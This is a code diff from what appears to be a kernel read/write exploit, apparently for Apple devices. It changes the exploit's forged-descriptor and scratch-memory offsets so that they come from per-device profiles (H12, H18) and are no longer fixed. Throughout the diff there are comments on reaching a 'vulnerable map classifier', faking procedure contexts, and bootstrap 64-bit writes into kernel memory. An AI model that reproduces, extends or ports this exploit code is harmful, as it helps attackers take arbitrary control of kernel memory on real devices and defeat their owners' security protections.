@@ -27,13 +27,44 @@ static NSString *const KRWErrorDomain = @"com.0xjohnny.krw";
 static const uint64_t kScratchChildAOffset = 0x800ULL;
 static const uint64_t kScratchChildBOffset = 0xa00ULL;
 static const uint64_t kScratchAuxOffset = 0xc00ULL;
-static const uint64_t kReadAuxLinkOffset = 0x2748ULL;
-static const uint64_t kReadEnvelopeOffset = 0x2750ULL;
+// H18 profiles publish the post-parser pointer pair at a build-specific
+// offset; the auxiliary link and read envelope follow it at +0x38/+0x40.
+// H12 profiles keep the legacy pair at +0x2748/+0x2750.
+static uint64_t KRWReadAuxLinkOffset(const KRWTargetProfile *profile) {
+    return profile->readPostObjectLinkOffset != 0
+        ? (uint64_t)profile->readPostObjectLinkOffset + 0x38ULL
+        : 0x2748ULL;
+}
+
+static uint64_t KRWReadEnvelopeOffset(const KRWTargetProfile *profile) {
+    return KRWReadAuxLinkOffset(profile) + sizeof(uint64_t);
+}
+
+// The read graph ends just above the H18 post-object link.  H12 profiles use
+// the legacy end at +0x2758.
+static uint64_t KRWReadGraphEndOffset(const KRWTargetProfile *profile) {
+    return profile->readPostObjectLinkOffset != 0
+        ? (uint64_t)profile->readPostObjectLinkOffset + 0x48ULL
+        : 0x2758ULL;
+}
+// H12 profiles keep the legacy +0x2710 zero-redirect boundary.
+static uint64_t KRWZeroRedirectLimitOffset(const KRWTargetProfile *profile) {
+    return profile->readPostObjectLinkOffset != 0
+        ? (uint64_t)profile->readPostObjectLinkOffset
+        : 0x2710ULL;
+}
+
+// The H12 layout retains the legacy +0x160 parser bind-vector slot.
+static uint64_t KRWExactBindVectorOffset(const KRWTargetProfile *profile) {
+    return profile->exactBindVectorOffset != 0
+        ? (uint64_t)profile->exactBindVectorOffset
+        : 0x160ULL;
+}
 // H18's native type-1 descriptors are required to reach the vulnerable map
 // classifier.  A second class-4 pair temporarily restores x19 from this tiny
 // scratch procedure, whose sole type-10 descriptor takes the no-output helper
-// path after the target has been cleared.  Keep it below the Duo read relay's
-// post-object link at +0x2710.
+// path after the target has been cleared.  Keep it below the profile's
+// post-object link.
 static const uint64_t kZeroRedirectProcedureOffset = 0x2500ULL;
 static const uint64_t kZeroRedirectVectorOffset = 0x2620ULL;
 static const uint64_t kZeroRedirectDescriptorOffset = 0x2640ULL;
@@ -55,15 +86,18 @@ static const NSUInteger kExactStateCount = 9;
 static const NSUInteger kExactStateRecordCount = kExactStateCount;
 static const uint64_t kExactStateStride = 0x10ULL;
 // The exact carrier exposes one forged output descriptor.  Retain two pointer
-// slots because the read carrier temporarily borrows +0x2748/+0x2750; repair
-// both before the next exact write, while the output parser consumes slot zero.
-static const uint64_t kExactDescriptorVectorOffset = 0x2748ULL;
+// slots because the read carrier temporarily borrows the H18 aux/envelope
+// pair; repair both before the next exact write, while the output parser
+// consumes slot zero.
+static uint64_t KRWExactDescriptorVectorOffset(const KRWTargetProfile *profile) {
+    return KRWReadAuxLinkOffset(profile);
+}
 static const NSUInteger kExactBindVectorCapacity = 2;
 // H16/H11/H18 parser paths have a second, independent bind-validation vector
-// at procedure +0x160. Its type-10 sentinel must not reuse the exact output
-// descriptor: doing so also aliases metadata type +0x08 onto fake-context
-// state +0x1d8 and prevents the subtype-5 value from reaching procedure
-// accumulator +0x1f0.
+// at the profile's exactBindVectorOffset. Its type-10 sentinel must not reuse
+// the exact output descriptor: doing so also aliases metadata type +0x08 onto
+// fake-context state +0x1d8 and prevents the subtype-5 value from reaching
+// procedure accumulator +0x1f0.
 static const uint64_t kExactBindSentinelVectorOffset = 0x2880ULL;
 static const uint64_t kExactBindSentinelDescriptorOffset = 0x28a0ULL;
 static const uint64_t kExactBindSentinelMetadataOffset = 0x2920ULL;
@@ -994,7 +1028,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                _profile->scratchSize, &scratchEnd) ||
         __builtin_add_overflow(base, kKernelDataProofSpan, &reservedEnd) ||
         reservedEnd > scratchEnd ||
-        kReadEnvelopeOffset + sizeof(uint64_t) >
+        KRWReadEnvelopeOffset(_profile) + sizeof(uint64_t) >
             kKernelDataProofOffset ||
         kKernelDataProofOffset + kKernelDataProofSpan >
             kExactBindSentinelVectorOffset) {
@@ -2030,7 +2064,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             context + 0xa0,
             procedure + 0x98, procedure + 0xb8,
             procedure + 0x148, procedure + 0x150,
-            procedure + 0x160, procedure + 0x168,
+            procedure + KRWExactBindVectorOffset(_profile),
+            procedure + KRWExactBindVectorOffset(_profile) + 8,
             procedure + 0x1f0,
         };
         const char *names[] = {
@@ -2330,7 +2365,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                &scratchEnd) ||
         procedure + 0x110 > vector || vector + 8 > descriptor ||
         descriptor + 0x78 > scratchEnd ||
-        descriptor + 0x78 > self.scratchAddress + 0x2710ULL) {
+        descriptor + 0x78 > self.scratchAddress +
+            KRWZeroRedirectLimitOffset(_profile)) {
         return [self fail:@"zero redirect exceeds pinned H18 scratch"
                          code:23 error:error];
     }
@@ -2630,7 +2666,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         __builtin_add_overflow(self.scratchAddress, kExactScratchEndOffset,
                                &exactEnd) ||
         __builtin_add_overflow(self.scratchAddress,
-                               kExactDescriptorVectorOffset,
+                               KRWExactDescriptorVectorOffset(_profile),
                                &descriptorVectorStart) ||
         __builtin_add_overflow(descriptorVectorStart,
                                kExactBindVectorCapacity * sizeof(uint64_t),
@@ -2734,7 +2770,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     EXACT_SCRATCH_WRITE(procedure + 0xc0, 0);
     // The caller iterates [procedure+0x100,+0x108) and writes through the
     // matching one-slot +0x118 range.  Keep this vector at exactly one entry;
-    // the larger parser-driven span is installed independently at +0x160.
+    // the larger parser-driven span is installed independently at the
+    // profile's exactBindVectorOffset.
     EXACT_SCRATCH_WRITE(procedure + 0x100, descriptorVector);
     EXACT_SCRATCH_WRITE(procedure + 0x108, descriptorVector + 8);
     // The exact-write controls replace +0x118/+0x120 with the requested output
@@ -2815,8 +2852,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                           kExactStateRecordCount * kExactStateStride <=
                       kScratchChildAOffset,
               @"exact state vector/cache packing is outside protected gaps");
-    NSCAssert(kExactDescriptorVectorOffset >= kScratchAuxOffset + 0xb0 &&
-                  kExactDescriptorVectorOffset +
+    NSCAssert(KRWExactDescriptorVectorOffset(_profile) >= kScratchAuxOffset + 0xb0 &&
+                  KRWExactDescriptorVectorOffset(_profile) +
                           kExactBindVectorCapacity * sizeof(uint64_t) <=
                       kExactFakeProcedureOffset &&
                   kExactBindSentinelMetadataOffset + 0x58 <=
@@ -2827,7 +2864,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                       kExactFakeProcedureOffset &&
                   kExactTriplesOffset + 0x18 <= kExactScratchEndOffset &&
                   (kKernelDataProofOffset & 7) == 0 &&
-                  kReadEnvelopeOffset + sizeof(uint64_t) <=
+                  KRWReadEnvelopeOffset(_profile) + sizeof(uint64_t) <=
                       kKernelDataProofOffset &&
                   kKernelDataProofOffset + kKernelDataProofSpan <=
                       kExactBindSentinelVectorOffset &&
@@ -2839,11 +2876,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                   kExactBindSentinelMetadataOffset + 0x58 <=
                       kExactFakeProcedureOffset,
               @"exact descriptor/graph packing is outside protected scratch");
-    NSCAssert(kReadAuxLinkOffset == kExactDescriptorVectorOffset &&
-                  kReadEnvelopeOffset ==
-                      kExactDescriptorVectorOffset + sizeof(uint64_t) &&
-                  kReadEnvelopeOffset + sizeof(uint64_t) ==
-                      kExactDescriptorVectorOffset +
+    NSCAssert(KRWReadAuxLinkOffset(_profile) == KRWExactDescriptorVectorOffset(_profile) &&
+                  KRWReadEnvelopeOffset(_profile) ==
+                      KRWExactDescriptorVectorOffset(_profile) + sizeof(uint64_t) &&
+                  KRWReadEnvelopeOffset(_profile) + sizeof(uint64_t) ==
+                      KRWExactDescriptorVectorOffset(_profile) +
                           kExactBindVectorCapacity * sizeof(uint64_t),
               @"read repair slots are outside the exact descriptor vector");
     if (startIndex > count) {
@@ -2996,7 +3033,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     const uint64_t descriptor = base + kExactDescriptorOffset;
     const uint64_t bindDescriptor =
         base + kExactBindSentinelDescriptorOffset;
-    const uint64_t descriptorVector = base + kExactDescriptorVectorOffset;
+    const uint64_t descriptorVector = base + KRWExactDescriptorVectorOffset(_profile);
     const uint64_t logVector = base + kExactLogVectorOffset;
     const uint64_t logBuffer = base + kExactLogBufferOffset;
     const BOOL accumulatorOneProbe =
@@ -3017,8 +3054,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 
     if (_exactDescriptorVectorNeedsRepair) {
         const uint64_t repairOffsets[] = {
-            kReadAuxLinkOffset,
-            kReadEnvelopeOffset,
+            KRWReadAuxLinkOffset(_profile),
+            KRWReadEnvelopeOffset(_profile),
         };
         for (NSUInteger i = 0;
              i < sizeof(repairOffsets) / sizeof(repairOffsets[0]); ++i) {
@@ -3260,12 +3297,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (hasPostObjectLink &&
         ((_profile->readPostObjectLinkOffset & 7) != 0 ||
          _profile->readPostObjectLinkOffset >
-             kReadAuxLinkOffset - 2 * sizeof(uint64_t))) {
+             KRWReadAuxLinkOffset(_profile) - 2 * sizeof(uint64_t))) {
         return [self fail:@"profile read post-object pair is outside the forged context"
                          code:31 error:error];
     }
     if (__builtin_add_overflow(f, _profile->scratchSize, &scratchEnd) ||
-        __builtin_add_overflow(f, 0x2758ULL, &readEnd) ||
+        __builtin_add_overflow(f, KRWReadGraphEndOffset(_profile), &readEnd) ||
         __builtin_add_overflow(f, 0x6faULL, &childEnd) ||
         readEnd > scratchEnd || childEnd > scratchEnd) {
         return [self fail:@"forged context exceeds pinned writable scratch"
@@ -3294,7 +3331,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                                                error:error]) return NO;
                 retargetLoads += 2;
             }
-            if (![self bootstrapWrite64AtAddress:f + kReadEnvelopeOffset
+            if (![self bootstrapWrite64AtAddress:f + KRWReadEnvelopeOffset(_profile)
                                            value:envelope
                                            error:error]) return NO;
             retargetLoads += 2;
@@ -3383,14 +3420,14 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             ElapsedMilliseconds(setupStart)]];
     }
     _exactDescriptorVectorNeedsRepair = YES;
-    if (![self bootstrapWrite64AtAddress:f + kReadAuxLinkOffset
+    if (![self bootstrapWrite64AtAddress:f + KRWReadAuxLinkOffset(_profile)
                                    value:aux error:error]) return NO;
     completedLoads += 2;
     [self emit:[NSString stringWithFormat:
         @"READ_SETUP PROGRESS phase=links current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
         (unsigned long)completedLoads, (unsigned long)totalLoads,
-        Hex64(f + kReadAuxLinkOffset), ElapsedMilliseconds(setupStart)]];
-    if (![self bootstrapWrite64AtAddress:f + kReadEnvelopeOffset
+        Hex64(f + KRWReadAuxLinkOffset(_profile)), ElapsedMilliseconds(setupStart)]];
+    if (![self bootstrapWrite64AtAddress:f + KRWReadEnvelopeOffset(_profile)
                                    value:envelope error:error]) return NO;
     _readContextEnvelope = envelope;
     _readContextReady = YES;
